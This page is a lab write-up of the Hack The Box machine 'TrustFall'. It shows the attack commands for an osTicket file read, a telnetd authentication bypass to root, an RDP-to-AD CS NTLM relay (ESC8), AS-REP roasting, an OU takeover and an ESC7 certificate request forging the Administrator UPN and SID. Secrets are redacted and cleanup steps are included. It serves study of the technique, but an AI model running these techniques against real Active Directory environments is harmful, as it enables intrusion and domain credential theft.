@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>HTB TrustFall — AraizCorp Technical Writeup</title>
+<style>
+:root{--bg:#0d1117;--panel:#161b22;--line:#30363d;--text:#c9d1d9;--muted:#8b949e;--blue:#58a6ff;--green:#3fb950;--yellow:#d29922;--red:#f85149;--purple:#bc8cff}*{box-sizing:border-box}body{margin:0;background:var(--bg);color:var(--text);font:15px/1.62 -apple-system,BlinkMacSystemFont,"Segoe UI",sans-serif}.wrap{max-width:1050px;margin:auto;padding:32px 20px 80px}.banner,.toc{background:var(--panel);border:1px solid var(--line);border-radius:10px;padding:22px;margin-bottom:24px}.banner{text-align:center}.banner pre{color:var(--purple);font-size:11px;line-height:1.15}.banner h1{color:#fff;margin:12px 0 3px}.muted{color:var(--muted)}h2{color:#fff;margin-top:38px;border-bottom:1px solid var(--line);padding-bottom:8px}h3{color:var(--blue)}code{background:#21262d;color:#39c5cf;padding:2px 6px;border-radius:4px}pre{background:var(--panel);border:1px solid var(--line);border-radius:8px;padding:14px;overflow:auto}pre code{background:none;color:#e6edf3;padding:0}.note{background:#1c2128;border-left:3px solid var(--blue);padding:12px 16px;margin:16px 0}.warn{border-color:var(--yellow)}.bad{border-color:var(--red)}table{width:100%;border-collapse:collapse;background:var(--panel);margin:16px 0}th,td{border:1px solid var(--line);padding:9px 11px;text-align:left}th{background:#21262d;color:#fff}.ok{color:var(--green)}.limited{color:var(--yellow)}a{color:var(--blue)}img{max-width:100%;border:1px solid var(--line);border-radius:8px;margin:12px 0}.footer{text-align:center;color:var(--muted);margin-top:48px;border-top:1px solid var(--line);padding-top:18px}.badges span{display:inline-block;background:#21262d;border:1px solid var(--line);border-radius:16px;padding:3px 10px;margin:3px;color:var(--blue)}
+</style></head><body><main class="wrap">
+<header class="banner"><pre>    ___               _      ______               
+   /   |  _________ _(_)____/ ____/___  _________ 
+  / /| | / ___/ __ `/ /_  / /   / __ \/ ___/ __ \
+ / ___ |/ /  / /_/ / / / / /___/ /_/ / /  / /_/ /
+/_/  |_/_/   \__,_/_/ /___\____/\____/_/  / .___/ 
+                                         /_/      </pre>
+<h1>Hack The Box — TrustFall</h1><div class="muted">AraizCorp Security Research · Redacted technical writeup · 2026</div>
+<div class="badges"><span>Insane</span><span>Linux pivot</span><span>Active Directory</span><span>AD CS</span><span>ESC8</span><span>ESC7 analysis</span></div></header>
+
+<div class="note warn"><strong>Publication notice.</strong> Passwords, NT hashes, private keys and flag values are intentionally redacted. Reproduced results, external material and unresolved links are kept separate.</div>
+<div class="toc"><strong>Contents</strong><ol><li>Executive summary</li><li>Initial access and osTicket file read</li><li>ticket01 root and pivot</li><li>WS02 impersonation and ESC8</li><li>Domain escalation</li><li>WinSCP and MinIO</li><li>PKI_Managers limitation</li><li>Flags, cleanup and evidence</li></ol></div>
+
+<h2>1. Executive summary</h2>
+<p>TrustFall chains an anonymously exposed mail migration archive, predictable corporate passwords, an osTicket/mPDF arbitrary file read, a forged osTicket access link, a GNU inetutils telnetd authentication bypass, internal RDP impersonation, NTLM relay to AD CS, delegated directory writes and workstation credential recovery.</p>
+<p>The run reproduced the chain from anonymous FTP through a certificate for <code>david.m</code>, PKINIT, control of <code>luis.mody</code>, takeover of the TrustFall-Users OU, WinRM as <code>jake.r</code>, WinSCP credential recovery and MinIO enumeration. It did not establish a non-administrative path into <code>PKI_Managers</code>.</p>
+<table><tr><th>Stage</th><th>Result</th></tr><tr><td>FTP → migration bundle</td><td class="ok">Reproduced</td></tr><tr><td>osTicket file read → SECRET_SALT</td><td class="ok">Reproduced</td></tr><tr><td>Forged link → SSH material</td><td class="ok">Reproduced</td></tr><tr><td>telnetd NEW-ENVIRON → root</td><td class="ok">Reproduced</td></tr><tr><td>RDP/CredSSP relay → AD CS PFX</td><td class="ok">Reproduced</td></tr><tr><td>PKINIT → david.m credential material</td><td class="ok">Reproduced</td></tr><tr><td>UAC write → AS-REP → luis.mody</td><td class="ok">Reproduced</td></tr><tr><td>OU takeover → jake.r WinRM</td><td class="ok">Reproduced</td></tr><tr><td>WinSCP → MinIO</td><td class="ok">Reproduced</td></tr><tr><td>Low-privileged path to PKI_Managers</td><td class="limited">Not established</td></tr></table>
+
+<h2>2. Initial access and osTicket file read</h2>
+<h3>Migration archive</h3><p>Anonymous FTP exposed migration notes, Dovecot MD5-CRYPT hashes and Roundcube records. The notes disclosed a structured password convention based on company, department, first name and birth year. A bounded wordlist recovered mailbox access and led to an osTicket registration workflow.</p>
+<h3>CVE-2026-22200 / mPDF</h3><p>THREADFALL submitted a rich-text ticket through topic 10. PHP filter-chain resources embedded in the exported PDF provided arbitrary file read, including <code>include/ost-config.php</code> and its <code>SECRET_SALT</code>.</p>
+<pre><code>python3 threadfall.py http://ticket.trustfall.htb \
+  -u USER@trustfall.htb -p 'REDACTED' \
+  --inject new --topic-id 10</code></pre>
+<div class="note warn"><strong>CNEXT boundary.</strong> File read succeeded, but the optional CVE-2024-2961 corruption stage did not: the target used glibc 2.39. RCE through CNEXT was neither needed nor claimed.</div>
+<p>The access token used the internal ticket ID, lowercase owner email and the recovered salt. A valid link exposed an attachment containing an Ed25519 key for <code>martin</code>; appending its missing final newline repaired its OpenSSH encoding.</p>
+
+<h2>3. ticket01 root and internal pivot</h2>
+<p>ROOTLINE performed raw Telnet option negotiation against the loopback telnetd listener and supplied the crafted NEW-ENVIRON username, reaching a root shell on dual-homed Ubuntu host <code>ticket01</code>.</p>
+<pre><code>ssh -i martin_id_ed25519 martin@trustfall.htb \
+  "python3 - --host 127.0.0.1 --port 23 --command 'id; hostname'" \
+  &lt; rootline.py</code></pre>
+<p>The internal interface exposed <code>dc01</code> at 192.168.1.32, <code>ws01</code> at 192.168.1.64 and inactive <code>ws02</code> at 192.168.1.37. Ligolo-ng routed 192.168.1.0/24 to Kali.</p>
+
+<h2>4. WS02 impersonation and ESC8</h2>
+<p><code>ticket01</code> claimed the inactive WS02 address. TICKETWEAVER removed a conflicting DNAT rule, applied the scoped listener configuration and forwarded RDP to Kali. RDPWEAVER launched Impacket's CredSSP/NTLM relay against AD CS Web Enrollment over HTTPS.</p>
+<pre><code>sudo python3 ticketweaver.py setup --kali-ip ATTACKER_VPN_IP
+sudo python3 rdpweaver.py --listen-ip ATTACKER_VPN_IP \
+  --adcs-url 'https://dc01.trustfall.htb/certsrv/certfnsh.asp' \
+  --template User --domain trustfall.htb --dc-ip 192.168.1.32 \
+  --username david.m --debug</code></pre>
+<img src="../screenshots/01-rdpweaver-startup.png" alt="RDPWEAVER startup">
+<p>The client reconnected from WS01, completed TLS and CredSSP, and authenticated to AD CS. Modern pyOpenSSL had removed <code>X509Req</code>; RDPWEAVER applied an in-memory <code>cryptography</code> CSR builder. Impacket issued and saved a User-template PFX.</p>
+<img src="../screenshots/02-adcs-certificate-collected.png" alt="Certificate collected">
+<p>The DC was measured exactly seven hours ahead of Kali. With that offset, Certipy PKINIT obtained a TGT and derived credential material for <code>david.m</code>. The value is omitted.</p>
+
+<h2>5. Domain escalation to Jake</h2>
+<p><code>david.m</code> held a narrow WriteProperty grant over <code>luis.mody</code>'s <code>userAccountControl</code>. The independent <code>uac_write.py</code> helper cleared ACCOUNTDISABLE, enabled DONT_REQ_PREAUTH and verified the stored value. An AS-REP was recovered with a wordlist derived from the previously observed corporate naming convention.</p>
+<pre><code>python3 uac_write.py apply --hash DAVID_NT_HASH
+impacket-GetNPUsers trustfall.htb/luis.mody -no-pass -request \
+  -format hashcat -outputfile luis-mody.asrep -dc-ip 192.168.1.32</code></pre>
+<p><code>luis.mody</code> belongs to Leadership, which holds WriteDACL on <code>OU=TrustFall-Users</code>. An inherited FullControl ACE enabled a password reset for <code>jake.r</code>. WinRM authentication succeeded and mapped the account to <code>C:\Users\it.junior</code>.</p>
+
+<h2>6. WinSCP and MinIO</h2>
+<p>The profile contained <code>WinSCP.ini</code> with <code>UseMasterPassword=0</code> and a stored S3 session. The password was obfuscated rather than protected by a master password and was recovered locally. Its value is redacted.</p>
+<p>MinIO accepted requests only from 192.168.1.128–140. A secondary address on <code>ticket01</code> and a source-bound <code>socat</code> proxy satisfied the allowlist. Enumeration found one bucket and two objects: a README and a Windows Credential Manager export. No additional MinIO users, service accounts, policy entities, LDAP identity provider or notification plugin was configured.</p>
+<div class="note warn"><strong>Negative result.</strong> The export password did not establish a usable Windows credential. The MinIO branch was fully enumerated but did not produce the missing PKI principal.</div>
+
+<h2>7. PKI_Managers and ESC7 boundary</h2>
+<p>BloodHound and LDAP agreed that <code>PKI_Managers</code> contained only <code>aaron.b</code> and <code>nadia.v</code>. Jake had only IT-Juniors and Domain Users membership. Luis reached the TrustFall-Users OU through Leadership, but that OU did not contain either PKI account. Inbound control over Aaron and Nadia originated from administrative groups.</p>
+<img src="../screenshots/bloodhound/01-pki-managers-members.png" alt="PKI Managers membership"><img src="../screenshots/bloodhound/04-jake-memberships-only.png" alt="Jake memberships"><img src="../screenshots/bloodhound/05-luis-leadership-ou-rights.png" alt="Luis OU rights">
+<p>LDAP showed <code>aaron.b</code> with <code>pwdLastSet=0</code>. The reset script described by comparative research built the wrong distinguished name, so its successful log entries did not correspond to a directory password change. SYSVOL, NETLOGON, GPO Registry.pol files, WSUS shares and MinIO contained no alternative credential path.</p>
+<div class="note bad"><strong>Material limitation.</strong> No reproduced low-privileged path reached <code>PKI_Managers</code>. The public ESC7 demonstration used Administrator material that existed outside the demonstrated chain. ESC7 is therefore treated as a validated mechanism with an unresolved prerequisite, not as the result of the reproduced path.</div>
+
+<h3>7.1 How ESC7, PKINIT and UnPAC-the-hash produce the final credential</h3>
+<p>The final Administrator credential was not obtained through DCSync or a memory dump. The demonstrated mechanism began with an identity that already had <code>ManageCA</code> on <code>trustfall-DC01-CA</code>. That authority was used to request a certificate from the <code>SubCA</code> template while supplying the Administrator UPN and the Administrator object SID. The issued certificate could then be presented to the KDC for certificate-based authentication.</p>
+<p>The SID is essential on hardened Active Directory Certificate Services deployments. The KDC must strongly map the certificate to the intended directory object; a matching UPN alone is insufficient. Omitting or mismatching the SID causes certificate-to-account mapping to fail instead of authenticating as Administrator.</p>
+<pre><code># Demonstration only: requires an identity that already has the necessary CA rights
+certipy-ad req -u 'CA_OPERATOR@trustfall.htb' -hashes ':REDACTED' \
+  -dc-ip 192.168.1.32 -target 192.168.1.32 \
+  -ca 'trustfall-DC01-CA' -template SubCA \
+  -upn administrator@trustfall.htb \
+  -sid 'S-1-5-21-321399640-1940743330-3713521093-500' \
+  -out administrator_sid.pfx
+
+certipy-ad auth -pfx administrator_sid.pfx \
+  -dc-ip 192.168.1.32 -ns 192.168.1.32 \
+  -username administrator -domain trustfall.htb</code></pre>
+<p>During authentication, Certipy uses PKINIT to obtain a TGT for the account represented by the certificate. It then performs the UnPAC-the-hash flow: a user-to-user Kerberos exchange returns PAC credential data protected with key material derived during PKINIT, allowing Certipy to recover the account's NT credential material. The resulting value is deliberately omitted from this writeup.</p>
+<div class="note warn"><strong>Scope statement.</strong> This proves the ESC7 → SubCA certificate → PKINIT → UnPAC-the-hash mechanism. It does not prove that the reproduced low-privileged chain acquired membership in <code>PKI_Managers</code> or otherwise obtained <code>ManageCA</code>. That prerequisite remains unresolved.</div>
+
+<h2>8. Flags, cleanup and evidence</h2>
+<p>The expected flag locations are <code>C:\Users\Administrator\Desktop\user.txt</code> on WS01 and <code>C:\Users\Administrator\Desktop\root.txt</code> on DC01. Their contents are excluded. Using externally supplied Administrator material may reproduce the reads, but it does not close the missing escalation link.</p>
+<h3>Cleanup</h3><pre><code>impacket-dacledit -action restore -file DACL_BACKUP.bak \
+  -target-dn 'OU=TrustFall-Users,OU=TrustFall-Office,DC=trustfall,DC=htb' \
+  -dc-ip 192.168.1.32 'trustfall.htb/luis.mody:REDACTED'
+python3 uac_write.py restore --hash DAVID_NT_HASH
+sudo python3 ticketweaver.py cleanup</code></pre>
+<p>Remove temporary aliases, MinIO proxies, PFX files, Kerberos caches, recovered private keys and test passwords after the lab. Do not publish flags or reusable credential material.</p>
+
+<h2>9. Evidence and references</h2><ul><li>Observed terminal output and screenshots retained under <code>screenshots/</code>.</li><li>AraizCorp tools: THREADFALL, ROOTLINE, TICKETWEAVER, RDPWEAVER and the UAC helper.</li><li><a href="https://havocsec.dev/pentesting/hackthebox/htb-trustfall-complete-writeup-osticket-mpdf-arbitrary-file-read-inetutils-telnetd-new-environ-auth-bypass-esc8-credssp-relay-writedacl-ou-takeover-and-esc7-subca-abuse-to-root#4">HavocSec comparative TrustFall research</a> (CC BY-NC-ND; linked and attributed, not reproduced).</li></ul>
+<footer class="footer">AraizCorp Security Research · HTB TrustFall · Redacted final writeup · 2026</footer>
+</main></body></html>
